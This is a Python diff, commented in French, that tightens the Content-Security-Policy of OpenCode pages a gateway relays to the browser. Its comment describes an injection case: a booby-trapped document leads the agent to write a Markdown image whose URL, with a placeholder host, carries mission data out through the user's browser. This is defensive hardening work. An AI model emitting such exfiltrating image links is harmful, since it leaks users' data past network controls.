@@ -88,3 +88,23 @@ def refused(method: str, target: str, headers, body: bytes | None, work: str) ->
         if value and not _inside(value if os.path.isabs(value) else os.path.join(base, value), work):
             return "dossier ou fichier hors de la mission"
     return None
+
+
+# Politique de sécurité des pages d'OpenCode relayées au navigateur. OpenCode 2.4.3 envoie img-src https: et
+# connect-src * : une image Markdown d'une réponse de l'agent (![](https://hote/?d=...)), qu'un document piégé
+# peut lui faire écrire, ferait sortir un extrait de la mission par le navigateur de l'utilisateur, hors de la
+# NetworkPolicy des sessions. La porte n'admet que l'origine de la session pour les images, médias, connexions.
+LOCAL_ONLY = {"img-src": "'self' data: blob:", "media-src": "'self' data: blob:", "connect-src": "'self'",
+              "font-src": "'self' data:", "frame-src": "'self' blob:", "object-src": "'none'",
+              "base-uri": "'self'", "form-action": "'self'"}
+DEFAULT_CSP = "default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline'"
+
+
+def page_csp(value: str | None) -> str:
+    """CSP d'OpenCode resserrée : directives de chargement et d'envoi limitées à l'origine de la session."""
+    kept = []
+    for part in (value or DEFAULT_CSP).split(";"):
+        name = part.strip().split(" ", 1)[0].lower()
+        if name and name not in LOCAL_ONLY:
+            kept.append(part.strip())
+    return "; ".join(kept + [f"{name} {sources}" for name, sources in LOCAL_ONLY.items()])
